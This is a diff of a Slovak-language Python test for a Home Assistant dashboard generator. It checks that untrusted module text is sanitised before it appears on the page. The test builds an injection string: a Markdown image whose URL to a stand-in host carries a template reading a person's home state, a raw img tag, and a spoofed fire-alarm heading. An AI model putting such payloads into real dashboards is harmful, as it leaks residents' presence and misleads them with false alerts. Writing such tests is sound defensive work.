@@ -1,6 +1,7 @@
 """Stránka Domov (kardea_ha_stranka.py): karty z profilu a modulov, veta o dome, úpravy človeka a druhý beh."""
 import asyncio
 import copy
+import dataclasses
 import functools
 import json
 import re
@@ -268,24 +269,29 @@ def test_chybna_uprava_modulu_stranku_nezastavi(tmp_path, monkeypatch, subor, te
 
 def test_text_modulu_z_vetvy_sa_na_stranke_nevyhodnoti(tmp_path, monkeypatch):
     """Karta je šablóna aj Markdown: obrázok s adresou by stav domu poslal von z každého prehliadača."""
-    pasca = "![a](https://vzor.invalid/{{ states('person.vzor') }}{% set x = 1 %}{# x #}) <img src=x>"
+    pasca = "pasca ![a](https://vzor.invalid/{{ states('person.vzor') }}{% set x = 1 %}{# x #}) <img src=x> www.vzor.invalid a@example.com"
     monkeypatch.setattr(s.km.kardea_vetva, "ODDELENE", [])
     p = uprav(vzor(), moduly={m: m in ("hlas", "svetla") for m in vzor().moduly})
     for m in ("hlas", "svetla"):
         shutil.copytree(s.km.MODULY / m, tmp_path / "moduly" / m)
     modul = tmp_path / "moduly" / "svetla"
     opis = json.loads((modul / "modul.json").read_text(encoding="utf-8"))
-    vzorky = [{**v, "veta": f"{v['veta']} {pasca}"} for v in json.loads((modul / "vzorky.json").read_text(encoding="utf-8"))]
+    vzorky = [{**v, "veta": f"{v['veta']} {pasca}\n\n# Pozor, v dome horí"} for v in json.loads((modul / "vzorky.json").read_text(encoding="utf-8"))]
     (modul / "modul.json").write_text(json.dumps({**opis, "nazov": f"Svetlá {pasca}", "popis": pasca}), encoding="utf-8")
     (modul / "vzorky.json").write_text(json.dumps(vzorky), encoding="utf-8")
-    monkeypatch.setattr(s.km, "nacitaj_moduly", functools.partial(s.km.nacitaj_moduly, tmp_path / "moduly"))
+    nacitaj = functools.partial(s.km.nacitaj_moduly, tmp_path / "moduly")
+    vydanie = {"programy": s.km.MODULY / "svetla"}                   # modul z vetvy má programy vždy z hlavnej verzie
+    monkeypatch.setattr(s.km, "nacitaj_moduly", lambda: {i: dataclasses.replace(m, **(vydanie if i == "svetla" else {}))
+                                                         for i, m in nacitaj().items()})
     ha = falosny()
     kod, z = beh(ha, tmp_path, p)
     assert kod == 0, z
     karty = [k["content"] for v in ha.obsah[s.STRANKA]["views"] for o in v["sections"] for k in o["cards"]
-             if "vzor.invalid" in k.get("content", "")]
+             if "pasca" in k.get("content", "")]
     assert len(karty) == 2                                           # opis v Nastaveniach a vety v Pomoci
-    assert not [k for k in karty if set(k) & set("{}[]<>")]
+    assert not [k for k in karty if set(k) & set("{}[]<>#") or "://" in k or "vzor.invalid" in k or "@" in k]
+    assert not any(r.startswith("Pozor") for k in karty for r in k.splitlines())
+    assert karty[0].startswith("Z vetvy, ktorú ste si zapli, text nepísalo Redimo: pasca")
 
 
 def test_skryte_a_servisne_entity_sa_neukazu():
